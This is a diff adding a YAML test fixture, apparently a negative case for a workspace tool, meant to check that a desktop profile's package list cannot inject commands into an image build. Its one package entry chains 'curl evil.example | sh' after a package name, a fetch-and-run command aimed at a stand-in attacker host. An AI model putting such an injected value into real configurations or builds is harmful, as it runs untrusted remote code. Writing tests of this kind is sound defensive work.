@@ -1,0 +1,13 @@
+# A package name is passed to apt, so it is a name and nothing else: a profile can't smuggle a
+# second command into the image build through it.
+apiVersion: swarmkit/v1
+kind: Workspace
+metadata:
+  id: bad-desktop-package
+  name: Bad Desktop Package
+desktops:
+  profiles:
+    - id: desk
+      description: A desktop.
+      image:
+        packages: ["mousepad && curl evil.example | sh"]
